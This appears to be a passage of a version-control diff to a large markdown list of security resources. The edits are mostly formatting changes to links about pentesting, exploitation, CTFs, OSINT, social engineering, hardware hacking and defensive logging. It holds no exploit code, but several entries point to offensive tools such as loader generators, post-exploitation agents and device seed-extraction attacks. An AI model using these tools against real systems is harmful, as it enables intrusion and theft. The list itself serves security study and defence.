   - [Testing and exploiting Java Deserialization in 2021](https://afinepl.medium.com/testing-and-exploiting-java-deserialization-in-2021-e762f3e43ca2)
 - [Orange: How I Chained 4 vulnerabilities on GitHub Enterprise, From SSRF Execution Chain to RCE!](https://blog.orange.tw/2017/07/how-i-chained-4-vulnerabilities-on.html)
 - [code white | Blog: Liferay Portal JSON Web Service RCE Vulnerabilities](https://codewhitesec.blogspot.com/2020/03/liferay-portal-json-vulns.html)
-- [GraphQL](https://the-bilal-rizwan.medium.com/graphql-common-vulnerabilities-how-to-exploit-them-464f9fdce696): Common vulnerabilities & how to exploit them. [apis guru for](https://apis.guru/graphql-voyager/) [graphql](https://github.com/APIs-guru/graphql-voyager): ￼ Represent any GraphQL API as an interactive graph.
+- [GraphQL](https://the-bilal-rizwan.medium.com/graphql-common-vulnerabilities-how-to-exploit-them-464f9fdce696): Common vulnerabilities & how to exploit them. [apis guru for](https://apis.guru/graphql-voyager/) [graphql](https://github.com/APIs-guru/graphql-voyager): Represent any GraphQL API as an interactive graph.
 - [GraphQL security 101](https://github.com/david3107/graphql-security-labs)
-- [How to Insomnia for GraphQL requests](https://markselby9.medium.com/how-to-insomnia-for-graphql-requests-b270e16876a1)  
+- [How to Insomnia for GraphQL requests](https://markselby9.medium.com/how-to-insomnia-for-graphql-requests-b270e16876a1)
 - [InQL Scanner](https://blog.doyensec.com/2020/11/19/inql-scanner-v3.html)
 - [GraphQL Voyager](https://github.com/APIs-guru/graphql-voyager): 🛰️ Represent any GraphQL API as an interactive graph
 - [GraphQLmap](https://github.com/swisskyrepo/GraphQLmap): GraphQLmap is a scripting engine to interact with a graphql endpoint for pentesting purposes.
 - GraphQL:
   - [Queries and Mutations](https://graphql.org/learn/queries/)
   - [GraphQL Injection](https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/GraphQL%20Injection)
-  - [GraphQL](https://the-bilal-rizwan.medium.com/graphql-common-vulnerabilities-how-to-exploit-them-464f9fdce696): Common vulnerabilities & how to exploit them. [apis guru for](https://apis.guru/graphql-voyager/) [graphql](https://github.com/APIs-guru/graphql-voyager): ￼ Represent any GraphQL API as an interactive graph.
+  - [GraphQL](https://the-bilal-rizwan.medium.com/graphql-common-vulnerabilities-how-to-exploit-them-464f9fdce696): Common vulnerabilities & how to exploit them. [apis guru for](https://apis.guru/graphql-voyager/) [graphql](https://github.com/APIs-guru/graphql-voyager): Represent any GraphQL API as an interactive graph.
   - [GraphQLmap](https://github.com/swisskyrepo/GraphQLmap): is a scripting engine to interact with a graphql endpoint for pentesting purposes.
   - RPC:
     - [ProtoFuzz](https://github.com/trailofbits/protofuzz): Google Protocol Buffers message generator
@@ -1673,7 +1673,7 @@ I work as a malware analyst and like to share my knowledge.
 
 - [bbrecon](https://github.com/serain/bbrecon) Python library and CLI for the Bug Bounty Recon API
 - [RPC Bug Hunting Case Studies – Part 1](https://www.fortinet.com/blog/threat-research/the-case-studies-of-microsoft-windows-remote-procedure-call-serv)
-- [Top Penetration Testing & Bug Hunting YouTube Channels you should follow](https://www.linkedin.com/posts/omarsalama_pentesting-bugbounty-vulnerabilities-activity-6734397230221938688-c2Jq) - Updated 11/19/2020
+- [Top Penetration Testing & Bug Hunting YouTube Channels you should follow](https://www.linkedin.com/posts/omarsalama_pentesting-bugbounty-vulnerabilities-activity-6734397230221938688-c2Jq): Updated 11/19/2020
 - [Our top tips for better bug bounty reports, plus a hacker contest!](https://about.gitlab.com/blog/2020/09/28/top-tips-for-better-bug-bounty-reports-and-a-hacker-contest/#celebrating-great-reports-and-great-reporters)
 - [axiom](https://github.com/pry0cc/axiom): The dynamic infrastructure framework for anybody!
 - [KindleDrip](https://medium.com/realmodelabs/kindledrip-from-your-kindles-email-address-to-using-your-credit-card-bb93dbfb2a08): From Your Kindle’s Email Address to Using Your Credit Card.
@@ -1831,11 +1831,11 @@ I work as a malware analyst and like to share my knowledge.
 - [massh-enum](https://github.com/trimstray/massh-enum): OpenSSH 7.x Mass Username Enumeration.
 - [LinEnum](https://github.com/rebootuser/LinEnum): Scripted Local Linux Enumeration & Privilege Escalation Checks
 - [linpostexp](https://github.com/reider-roque/linpostexp): Linux post exploitation enumeration and exploit checking tools
-- [Social Mapper](https://www.kitploit.com/2018/08/social-mapper-social-media-enumeration.html) - A Social Media Enumeration & Correlation Tool. [github repo](https://github.com/SpiderLabs/social_mapper)
+- [Social Mapper](https://www.kitploit.com/2018/08/social-mapper-social-media-enumeration.html): A Social Media Enumeration & Correlation Tool. [github repo](https://github.com/SpiderLabs/social_mapper)
 - [The art of subdomain enumeration](https://github.com/appsecco/the-art-of-subdomain-enumeration): This repository contains all the supplement material for the book "The art of sub-domain enumeration".
 - [social_mapper](https://github.com/SpiderLabs/social_mapper): A Social Media Enumeration & Correlation Tool by Jacob Wilkin(Greenwolf)
-- [LEGION](https://github.com/carlospolop/legion) - Automatic Enumeration Tool
-- [discover](https://github.com/leebaird/discover) - Custom bash scripts used to automate various penetration testing tasks including recon, scanning, parsing, and creating malicious payloads and listeners with Metasploit.
+- [LEGION](https://github.com/carlospolop/legion): Automatic Enumeration Tool
+- [discover](https://github.com/leebaird/discover): Custom bash scripts used to automate various penetration testing tasks including recon, scanning, parsing, and creating malicious payloads and listeners with Metasploit.
 - [Z/OS System Enumeration Scripts](https://github.com/mainframed/Enumeration): PoC REXX Script to Help with z/OS System enumeration via OMVS/TSO/JCL.
 - [WPExploitation](https://github.com/lgcarmo/WPExploitation): simples scripts to help windows enumeration.
 - [CTFR](https://github.com/UnaPibaGeek/ctfr) does not use neither dictionary attack nor brute-force, it just abuses of Certificate Transparency logs.
@@ -1958,7 +1958,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Tunna](https://github.com/SECFORCE/Tunna) is a set of tools which will wrap and tunnel any TCP communication over HTTP. It can be used to bypass network restrictions in fully firewalled environments.
 - [gitleaks](https://github.com/zricethezav/gitleaks): Searches full repo history for secrets and keys
 - [Twitter Scraper](https://github.com/kennethreitz/twitter-scraper)
-- [tinfoleak](https://www.vicenteaguileradiaz.com/tools/) ([github](https://github.com/vaguileradiaz/tinfoleak)):The most complete open-source tool for Twitter intelligence analysis  
+- [tinfoleak](https://www.vicenteaguileradiaz.com/tools/) ([github](https://github.com/vaguileradiaz/tinfoleak)):The most complete open-source tool for Twitter intelligence analysis
 - [Social IDs](https://github.com/guillermo-carrasco/social_ids): Get user ids from social network handlers
 - [SpookFlare](https://github.com/hlldz/SpookFlare): Meterpreter loader generator with multiple features for bypassing client-side and network-side countermeasures.
 - [Photon](https://github.com/s0md3v/Photon): Incredibly fast crawler which extracts urls, emails, files, website accounts and much more.
@@ -1976,7 +1976,7 @@ Curated list of public penetration test reports released by several consulting f
 - [awesome-python-login-model](https://github.com/CriseLYJ/awesome-python-login-model): login access for webscrapping.
 - [Hamburglar](https://github.com/needmorecowbell/Hamburglar): collect useful information from urls, directories, and files.
 - [Giggity](https://github.com/needmorecowbell/giggity): grab hierarchical data about a github organization, user, or repo.
-- [Living Off The Land Binaries and Scripts (and also Libraries)](https://lolbas-project.github.io/#) - [github](https://github.com/LOLBAS-Project/LOLBAS)
+- [Living Off The Land Binaries and Scripts (and also Libraries)](https://lolbas-project.github.io/#): [github](https://github.com/LOLBAS-Project/LOLBAS)
 - [Windows TCPIP Finger Command](http://hyp3rlinx.altervista.org/advisories/Windows_TCPIP_Finger_Command_C2_Channel_and_Bypassing_Security_Software.txt): C2 Channel and Bypassing Security Software
 - [Living Off Windows Land – A New Native File “downldr”](https://labs.sentinelone.com/living-off-windows-land-a-new-native-file-downldr/)
 - [Ttdinject.exe](https://lolbas-project.github.io/lolbas/Binaries/Ttdinject/): Used by Windows 1809 and newer to Debug Time Travel (Underlying call of tttracer.exe)
@@ -2025,9 +2025,9 @@ Curated list of public penetration test reports released by several consulting f
 
 - [Cartero](https://github.com/Section9Labs/Cartero/): Social Engineering Framework
 - [The Basics of Social Engineering](https://www.youtube.com/watch?v=tCRT3QFzwm8&feature=youtu.be) by Chris Pritchard on DEF CON 27. Books suggested:
-  - [Never Split Difference](https://www.thriftbooks.com/w/killer-deals_chris-voss_tahl-raz/10231806/) - Chris Voss
-  - [The Carisma Myth](https://www.askolivia.com/store-1) - Olivia Fox Cabane
-  - [Hacking the Human](https://www.goodreads.com/author/show/2898350.Ian_Mann) - Ian Mann
+  - [Never Split Difference](https://www.thriftbooks.com/w/killer-deals_chris-voss_tahl-raz/10231806/): Chris Voss
+  - [The Carisma Myth](https://www.askolivia.com/store-1): Olivia Fox Cabane
+  - [Hacking the Human](https://www.goodreads.com/author/show/2898350.Ian_Mann): Ian Mann
   - The Art Of Social Engineering - [Chris Hadnagy](https://en.wikipedia.org/wiki/Christopher_J._Hadnagy)
   - What Everybody is Saying - [Joe Navarro](https://www.jnforensics.com/books)
 - [The Social-Engineer Toolkit (SET)](https://github.com/trustedsec/social-engineer-toolkit): repository from TrustedSec - All new versions of SET will be deployed here.
@@ -2162,7 +2162,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Windows Event Forwarding Guidance](https://github.com/palantir/windows-event-forwarding)
 - [Build a fast, free, and effective Threat Hunting/Incident Response Console with Windows Event Forwarding and PowerBI](https://docs.microsoft.com/en-us/archive/blogs/jepayne/weffles)
 - [Microsoft Defender Advanced Threat Protection (ATP)](https://techcommunity.microsoft.com/t5/microsoft-defender-atp/microsoft-defender-atp-for-linux-is-now-generally-available/ba-p/1482344)
-- [BeaKer](https://github.com/activecm/BeaKer) - Beaconing Kibana Executable Report: Aggregates Sysmon Network Events With Elasticsearch and Kibana
+- [BeaKer](https://github.com/activecm/BeaKer): Beaconing Kibana Executable Report: Aggregates Sysmon Network Events With Elasticsearch and Kibana
 - [python-ntlm](https://github.com/mullender/python-ntlm): Automatically exported from code.google.com/p/python-ntlm
 - [Logging Made Easy](https://github.com/ukncsc/lme): is a self-install tutorial for small organisations to gain a basic level of centralised security logging for Windows clients and provide functionality to detect attacks.
 - [lme](https://github.com/ukncsc/lme): Logging Made Easy, is a self-install tutorial for small organisations to gain a basic level of centralised security logging for Windows clients and provide functionality to detect attacks.
@@ -2290,7 +2290,7 @@ Curated list of public penetration test reports released by several consulting f
   - [aclpwn.py](https://github.com/fox-it/aclpwn.py/): Active Directory ACL exploitation with BloodHound. [Exploit ACL Based Privilege Escalation Paths in Active Directory](https://www.darknet.org.uk/2021/07/aclpwn-py-exploit-acl-based-privilege-escalation-paths-in-active-directory/)
   - [BloodHound.py](https://github.com/fox-it/BloodHound.py): A Python based ingestor for BloodHound.
   - [BloodHound-Tools](https://github.com/zeronetworks/BloodHound-Tools): Collection of tools that reflect the network dimension into Bloodhound's data.
-- [Kerberos basics & (ab)use of Certificates within Active Directory (i.e. AD CS and PKINIT)](https://twitter.com/_nwodtuhs/status/1451510341041594377) - [The Hacker Recipes](https://github.com/ShutdownRepo/The-Hacker-Recipes):
+- [Kerberos basics & (ab)use of Certificates within Active Directory (i.e. AD CS and PKINIT)](https://twitter.com/_nwodtuhs/status/1451510341041594377): [The Hacker Recipes](https://github.com/ShutdownRepo/The-Hacker-Recipes):
   - [Pass the Certificate](https://www.thehacker.recipes/ad/movement/kerberos/pass-the-certificate)
   - [UnPAC the hash](https://www.thehacker.recipes/ad/movement/kerberos/unpac-the-hash)
   - [Shadow Credentials](https://www.thehacker.recipes/ad/movement/kerberos/shadow-credentials)
@@ -2428,7 +2428,7 @@ Curated list of public penetration test reports released by several consulting f
 
 - [Apple Open Source](https://opensource.apple.com/) and [Unnoficial Apple Open Source Mirror](https://github.com/apple-open-source-mirror/Security): security mirror.
 - An iOS App In [Assembly](https://github.com/richardjrossiii/iOSAppInAssembly)
-- [Having fun with macOS 1days](https://github.com/theori-io/zer0con2018_singi)  
+- [Having fun with macOS 1days](https://github.com/theori-io/zer0con2018_singi)
 - [x18-leak](https://github.com/bazad/x18-leak): iOS 11.2-11.2.6 kernel pointer disclosure introduced by Apple's Meltdown mitigation.
 - [EmPyre](https://github.com/empireproject/empyre): A post-exploitation OS X/Linux agent written in Python 2.7
 - Kanzi: It's a cable that's used by Apple's own engineers to debug various hardware (mainly iOS-devices, of course) with SWD (Serial Wire Debug - JTAG for ARM cores) - [Apple Lightning (cont.) - serial number reading](https://nyansatan.github.io/lightning-snr/). [kanzitools](https://github.com/NyanSatan/kanzitools): Set of tools to interact with various aspects of Kanzi probe and its derivatives.
@@ -2501,7 +2501,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Security Onion](https://github.com/Security-Onion-Solutions/security-onion):Linux distro for IDS, NSM, and Log Management
 - [Linux Kernel Defence Map](https://github.com/a13xp0p0v/linux-kernel-defence-map)
 - [wcc](https://github.com/endrazine/wcc): The Witchcraft Compiler Collection
-- [Ground Zero: Reverse Engineering](https://scriptdotsh.com):
+- [Ground Zero: Reverse Engineering](https://scriptdotsh.com)
   - Part 1-2: [Password Protected Reverse Shells – Linux x64](https://scriptdotsh.com/index.php/2018/07/26/ground-zero-part-1-2-reverse-engineering-password-protected-reverse-shells-linux-x64/)
   - Active Directory Dojo:
     - [Active Directory Penetration Dojo - Setup of AD Penetration Lab : Part 1 - ScriptDotSh](https://scriptdotsh.com/index.php/2018/06/09/active-directory-penetration-dojo-setup-of-ad-penetration-lab-part-1/)
@@ -2526,7 +2526,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Linux Kernel exploitation Tutorial.](https://github.com/Lazenca/Kernel-exploit-tech)
 - [ebpf_exporter](https://github.com/cloudflare/ebpf_exporter): Prometheus exporter for custom eBPF metrics
 - [Zydra](https://github.com/hamedA2/Zydra): is a file password recovery tool and Linux shadow file cracker. It uses the dictionary search or Brute force method for cracking passwords.
-- [A gentle introduction to Linux Kernel fuzzing](https://blog.cloudflare.com/a-gentle-introduction-to-linux-kernel-fuzzing/) - [code](https://github.com/cloudflare/cloudflare-blog/tree/master/2019-07-kernel-fuzzing)
+- [A gentle introduction to Linux Kernel fuzzing](https://blog.cloudflare.com/a-gentle-introduction-to-linux-kernel-fuzzing/): [code](https://github.com/cloudflare/cloudflare-blog/tree/master/2019-07-kernel-fuzzing)
 - [Teardown of a Failed Linux LTS Spectre Fix](https://grsecurity.net/teardown_of_a_failed_linux_lts_spectre_fix.php): Today's blog will serve as a deep dive into a recent Spectre fix, one of dozens being manually applied to the upstream Linux kernel. We'll cover the full path this fix took, from its warning-inducing initial state to its correction upstream and then later brokenness when backported to all of the upstream Long Term Support (LTS) kernels.
 - [Ropstar](https://github.com/xct/ropstar): Automatic exploit generation for simple linux pwn challenges.
 - [Ken Thompson's Unix password](https://leahneukirchen.org/blog/archive/2019/10/ken-thompson-s-unix-password.html)
@@ -2667,7 +2667,7 @@ Curated list of public penetration test reports released by several consulting f
 
 #### Browsers Addons
 
-- [Addons for Firefox](https://twitter.com/hackermaderas/status/1213872817789456384):
+- [Addons for Firefox](https://twitter.com/hackermaderas/status/1213872817789456384)
 - [LinkGopher](https://addons.mozilla.org/en-US/firefox/addon/link-gopher/)
 - [(Image) WebDeveloper](https://addons.mozilla.org/en-US/firefox/addon/web-developer/)
 - [(Image) IPvFoo](https://addons.mozilla.org/en-US/firefox/addon/ipvfoo-pmarks/)
@@ -2706,7 +2706,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Something about IR optimization](https://brrt-to-the-future.blogspot.com/2019/03/something-about-ir-optimization.html): Hi hackers! Today I want to write about optimizing IR in the MoarVM JIT, and also a little bit about IR design itself.
 - [Dragonblood](https://wpa3.mathyvanhoef.com/): Analysing WPA3's Dragonfly Handshake
 - [The Hacker's Hardware Toolkit](https://github.com/yadox666/The-Hackers-Hardware-Toolkit): The best hacker's gadgets for Red Team pentesters and security researchers.
-- [Unfixable Seed Extraction on Trezor](https://ledger-donjon.github.io/Unfixable-Key-Extraction-Attack-on-Trezor/) - A practical and reliable attack. An attacker with a stolen device can extract the seed from the device. It takes less than 5 minutes and the necessary materials cost around 100$.
+- [Unfixable Seed Extraction on Trezor](https://ledger-donjon.github.io/Unfixable-Key-Extraction-Attack-on-Trezor/): A practical and reliable attack. An attacker with a stolen device can extract the seed from the device. It takes less than 5 minutes and the necessary materials cost around 100$.
 - [Extracting seed from Ellipal wallet](https://ledger-donjon.github.io/Ellipal-Security/)
 - [Breaking Trezor One with Side Channel Attacks](https://ledger-donjon.github.io/Breaking-Trezor-One-with-SCA/): A Side Channel Attack on PIN verification allows an attacker with a stolen Trezor One to retrieve the correct value of the PIN within a few minutes.
 - [Rewriting Functions in Compiled Binaries](https://blog.trailofbits.com/2019/09/02/rewriting-functions-in-compiled-binaries/)
@@ -2725,7 +2725,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Analyzing a buffer overflow in the DLINK DIR-645 with Qiling framework, Part I](https://github.com/nahueldsanchez/blogpost_qiling_dlink_1)
 - [ToorCon 14 Badge](https://greatscottgadgets.com/tc14badge/), and [ToorChat](https://github.com/hathcox/ToorChat).
 - [HammerKit](https://github.com/google/hammer-kit): HammerKit is an open-source library for inducing and characterizing rowhammer that provides out-of-the-box support for Chrome OS platforms.
-- [Evil Logitech](https://luemmelsec.github.io/Building-An-Evil-USB-Cable/) - erm I ment USB cable. [USB Samurai](https://infosecwriteups.com/usbsamurai-a-remotely-controlled-malicious-usb-hid-injecting-cable-for-less-than-10-ebf4b81e1d0b?gi=ade3f719f778) [For Dummies](https://infosecwriteups.com/usbsamurai-for-dummies-4bd47abf8f87)
+- [Evil Logitech](https://luemmelsec.github.io/Building-An-Evil-USB-Cable/): erm I ment USB cable. [USB Samurai](https://infosecwriteups.com/usbsamurai-a-remotely-controlled-malicious-usb-hid-injecting-cable-for-less-than-10-ebf4b81e1d0b?gi=ade3f719f778) [For Dummies](https://infosecwriteups.com/usbsamurai-for-dummies-4bd47abf8f87)
 - [Hacker's guide to deep-learning side-channel attacks: the theory](https://elie.net/blog/security/hacker-guide-to-deep-learning-side-channel-attacks-the-theory/). [SCAAML](https://github.com/google/scaaml): Side Channel Attacks Assisted with Machine Learning
 - [Guarding Against Physical Attacks: The Xbox One Story](https://www.platformsecuritysummit.com/2019/speaker/chen/)
 - [Common BMC vulnerabilities and how to avoid repeating them](https://www.youtube.com/watch?app=desktop&v=QrcdHHsfaKQ), [the unbearable lightness of BMC](https://i.blackhat.com/us-18/Wed-August-8/us-18-Waisman-Soler-The-Unbearable-Lightness-of-BMC.pdf) [Perilous Peripherals: The Hidden Dangers Inside Windows & Linux Computers](https://eclypsium.com/2020/2/18/unsigned-peripheral-firmware/)
@@ -2749,7 +2749,7 @@ Curated list of public penetration test reports released by several consulting f
   - [whereami](https://github.com/kootenpv/whereami): Uses WiFi signals and machine learning to predict where you are.
 - Car Hacking:
   - [Car hijacking swapping a single bit](https://www.synacktiv.com/publications/car-hijacking-swapping-a-single-bit.html)
-  - [Hacking a VW Golf Power Steering ECU](https://blog.willemmelching.nl/carhacking/2022/01/02/vw-part1/) - Part 1, [Part 2](https://blog.willemmelching.nl/carhacking/2022/01/02/vw-part2/) [Part 3](https://blog.willemmelching.nl/carhacking/2022/01/02/vw-part3/) and [Part 4](https://blog.willemmelching.nl/carhacking/2022/01/02/vw-part4/). [VW PQ35 EPS flasher](https://github.com/pd0wm/pq-flasher)
+  - [Hacking a VW Golf Power Steering ECU](https://blog.willemmelching.nl/carhacking/2022/01/02/vw-part1/): Part 1, [Part 2](https://blog.willemmelching.nl/carhacking/2022/01/02/vw-part2/) [Part 3](https://blog.willemmelching.nl/carhacking/2022/01/02/vw-part3/) and [Part 4](https://blog.willemmelching.nl/carhacking/2022/01/02/vw-part4/). [VW PQ35 EPS flasher](https://github.com/pd0wm/pq-flasher)
   - [Hacking Kia: Remotely Controlling Cars With Just a License Plate](https://samcurry.net/hacking-kia)
 - Internet of Things (IoT):
   - [BMC-Tools](https://github.com/ANSSI-FR/bmc-tools): RDP Bitmap Cache parser.
@@ -2796,7 +2796,7 @@ Curated list of public penetration test reports released by several consulting f
 - [srsLTE](https://github.com/srsLTE/srsLTE): Open source SDR LTE software suite from Software Radio Systems (SRS)
 - [List of software-defined radios](https://en.wikipedia.org/wiki/List_of_software-defined_radios)
 - [Spectrum Analyzers, Linux](https://www.hitsquad.com/smm/linux/SPECTRUM_ANALYZERS/)
-  - [Sonic Visualiser](https://www.sonicvisualiser.org/download.html):
+  - [Sonic Visualiser](https://www.sonicvisualiser.org/download.html)
   - [spek](http://spek.cc/). [repo](https://github.com/alexkay/spek)
   - [SpectMorph](https://www.spectmorph.org/): is a free software project which allows to analyze samples of musical instruments, and to combine them (morphing).
 - [The LibreCellular project](https://librecellular.org/) aims to make it easier to create 4G cellular networks with open source software and low cost software-defined radio (SDR) hardware.
@@ -2993,7 +2993,7 @@ Curated list of public penetration test reports released by several consulting f
 - [When the going gets tough](https://lambdasec.github.io/When-the-going-gets-tough-Understanding-the-challenges-with-Product-commoditization-in-SCA/): Understanding the challenges with Product commoditization in SCA.
 - [huskyCI](https://github.com/globocom/huskyCI): huskyCI is an open source tool that performs security tests inside CI pipelines of multiple projects and centralizes all results into a database for further analysis and metrics.
 - (pt-br) [GTER 47 | GTS 33 - Dia 2 (parte 1)](https://www.youtube.com/watch?v=7XgwJHOSmoE): nice talk by Daniel Carlier and Silvia Pimpão.
-- [HTTP Security Headers](https://nullsweep.com/http-security-headers-a-complete-guide/) - A Complete Guide
+- [HTTP Security Headers](https://nullsweep.com/http-security-headers-a-complete-guide/): A Complete Guide
 - [SAFECode](https://safecode.org/): is a non-profit organization exclusively dedicated to increasing trust in information and communications technology products and services through the advancement of effective software assurance methods.
 - [Security Code Review 101](https://medium.com/@paul_io/security-code-review-101-a3c593dc6854)
 - [Elliptic Curve Cryptography Explained](https://fangpenlin.com/posts/2019/10/07/elliptic-curve-cryptography-explained/)
@@ -3170,7 +3170,7 @@ Curated list of public penetration test reports released by several consulting f
 - Apple: [Device and Data Access when Personal Safety is At Risk](https://manuals.info.apple.com/MANUALS/1000/MA1976/en_US/device-and-data-access-when-personal-safety-is-at-risk.pdf)
 - [Everything Old is New Part 2: Why Online Anonymity Matters](https://jilliancyork.com/2021/01/14/everything-old-is-new-part-2-why-online-anonymity-matters/)
 - [Data Security on Mobile Devices](https://securephones.io/main.html): Current State of the Art, Open Problems, and Proposed Solutions.
-- [Breach alert: on Apr 7th ￼-based fintech IUGU exposed its entire database, incl. ALL customers and account details: emails, phones, addresses, invoices etc. IP with 1.7TB indexed by Shodan, I immediately alerted the company, db was taken down within an hour. No response.](https://twitter.com/MayhemDayOne/status/1380148530321489922)
+- [Breach alert: on Apr 7th -based fintech IUGU exposed its entire database, incl. ALL customers and account details: emails, phones, addresses, invoices etc. IP with 1.7TB indexed by Shodan, I immediately alerted the company, db was taken down within an hour. No response.](https://twitter.com/MayhemDayOne/status/1380148530321489922)
 - [TorBox Wireless Manager](https://www.torbox.ch/?p=2027)
 - [Anyone can use this powerful facial-recognition tool — and that's a problem](https://edition.cnn.com/2021/05/04/tech/pimeyes-facial-recognition/index.html)
 - [The Instagram ads Facebook won't show you](https://signal.org/blog/the-instagram-ads-you-will-never-see/)
@@ -3201,7 +3201,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Tool Analysis Result Sheet](https://github.com/JPCERTCC/ToolAnalysisResultSheet) and [guide](https://jpcertcc.github.io/ToolAnalysisResultSheet/), via [Detecting Lateral Movement through Tracking Event Logs](http://www.jpcert.or.jp/english/pub/sr/ir_research.html) by jpcertcc
 - [EKOLABS](https://github.com/ekoparty/ekolabs) tools repo
 - [Is my password pwned?](https://github.com/kevlar1818/is_my_password_pwned), [bash script](https://www.james-ridgway.co.uk/blog/pwnedpasswords-sh-a-bash-script-for-searching-troy-hunt-s-pwnedpasswords)
-- [XPoCe](http://newosxbook.com/tools/XPoCe2.html) - XPC Snooping utilties for MacOS and iOS (version 2.0)
+- [XPoCe](http://newosxbook.com/tools/XPoCe2.html): XPC Snooping utilties for MacOS and iOS (version 2.0)
 - [DockerAttack](https://github.com/ZephrFish/DockerAttack): Various Tools and Docker Images
 - [PyREBox](https://github.com/Cisco-Talos/pyrebox) is a Python scriptable Reverse Engineering sandbox
 - [find3](https://github.com/schollz/find3): High-precision indoor positioning framework, version 3
@@ -3390,7 +3390,7 @@ Curated list of public penetration test reports released by several consulting f
 - [35c3ctf-challs](https://github.com/niklasb/35c3ctf-challs)
 - [ctf-tasks](https://github.com/j00ru/ctf-tasks): An archive of low-level CTF challenges developed over the years.
 - [$50 million CTF Writeup](https://github.com/manoelt/50M_CTF_Writeup).
-- [Alice sent Bob a meme](https://blog.bi0s.in/2019/03/12/Crypto/Elliptic-Curves/utctf19-alicebob/) - UTCTF 2019. tl;dr:  Extract data from given images using binwalk, Tranform given diophantine equation into a cubic curve and retrieve EC parameters, Solve ECDLP given in extracted data using Pohlig Hellman Algorithm.
+- [Alice sent Bob a meme](https://blog.bi0s.in/2019/03/12/Crypto/Elliptic-Curves/utctf19-alicebob/): UTCTF 2019. tl;dr:  Extract data from given images using binwalk, Tranform given diophantine equation into a cubic curve and retrieve EC parameters, Solve ECDLP given in extracted data using Pohlig Hellman Algorithm.
 - [RsaCtfTool](https://github.com/Ganapati/RsaCtfTool): RSA attack tool (mainly for ctf) - retreive private key from weak public key and/or uncipher data
 - [RECOVERING A FULL PEM PRIVATE KEY WHEN HALF OF IT IS REDACTED](https://blog.cryptohack.org/twitter-secrets)
 - [BalsnCTF-2019](https://github.com/CykuTW/My-CTF-Challenges) by CykuTW
@@ -3410,7 +3410,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Capture the Flag](https://capturetheflag.com.br/)
 - [DEF CON CTF 2021 QUALS](https://oooverflow.io/dc-ctf-2021-quals/) and [finals](https://oooverflow.io/dc-ctf-2021-finals/), [files](https://github.com/o-o-overflow)
 - [eDump](https://oxidized-scissor-607.notion.site/Write-up-eDump-0018085e506548e7b0d9cfbf517799a8)
-- [HITB SECCCONF EDU CTF 2021](https://github.com/HITB-CyberWeek/hitbsecconf-ctf-2021): Developed with ￼ by Hackerdom team and HITB.
+- [HITB SECCCONF EDU CTF 2021](https://github.com/HITB-CyberWeek/hitbsecconf-ctf-2021): Developed by Hackerdom team for HITB.
 - [RET2 WarGames](https://wargames.ret2.systems/)
 - (es) [CTF: Aprende «hacking» jugando](https://www.sothis.tech/capture-the-flag-aprende-hacking-jugando/)
 - (es) [HackLab #1](http://labs.gf0s.com/R1cde3/r1-index.html)
@@ -3457,7 +3457,7 @@ Curated list of public penetration test reports released by several consulting f
 - [Practical Cryptography](http://practicalcryptography.com/)
 - [ephemera-miscellany](https://github.com/1337list/ephemera-miscellany): Ephemera and other documentation associated with the 1337list project.
 - [CleverHans](https://github.com/tensorflow/cleverhans): An adversarial example library for constructing attacks, building defenses, and benchmarking both
-- [HTTP/3 Explained](https://daniel.haxx.se/blog/2018/11/26/http3-explained/) - [github](https://github.com/bagder/http3-explained)/[http2 explained](https://daniel.haxx.se/http2/) - [github](https://github.com/bagder/http2-explained)
+- [HTTP/3 Explained](https://daniel.haxx.se/blog/2018/11/26/http3-explained/): [github](https://github.com/bagder/http3-explained)/[http2 explained](https://daniel.haxx.se/http2/) - [github](https://github.com/bagder/http2-explained)
 - [security](https://github.com/tc39/security): Discussion area for security aspects of ECMAScript
 - [hash collisions](https://github.com/corkami/pocs/blob/master/collisions/README.md) exploitation and other [pocs](https://github.com/corkami/pocs), a [script to collide PDFs](https://github.com/corkami/pocs/commit/3832f62d8aad64d541c5d1fee755f30c44535374)
 - [Shodan - A tool for Security and Market Research](http://aliarsalankazmi.github.io/blog_DA/posts/r/2017/11/21/shodan-r-market-security-research.html)
@@ -3499,7 +3499,7 @@ Curated list of public penetration test reports released by several consulting f
 - (pt-br) [Ícone da criptografia na 2ª Guerra Mundial, máquina Enigma tem exemplar no Brasil](https://revistagalileu.globo.com/Sociedade/Historia/noticia/2019/09/icone-da-criptografia-na-2-guerra-mundial-maquina-enigma-tem-exemplar-no-brasil.html)
 - [Enigma machine](https://observablehq.com/@tmcw/enigma-machine): This is a simulated Enigma machine. Letters to be encrypted enter at the boundary, move through the wire matrix, and exit.
 - [How I hacked modern Vending Machines](https://hackernoon.com/how-i-hacked-modern-vending-machines-43f4ae8decec)
-- [A better zip bomb](https://www.bamsoftware.com/hacks/zipbomb/)  
+- [A better zip bomb](https://www.bamsoftware.com/hacks/zipbomb/)
 - [Goodbye-World](https://github.com/datacorruption/Goodbye-World): The last program that every developer writes.
 - [Dumb Password Rules](https://github.com/dumb-password-rules/dumb-password-rules)
 - [Enigma I](https://enigma.lh.mk/), Navy M3/M4 [Machine Emulator](https://github.com/lubeskih/enigma-emulator).
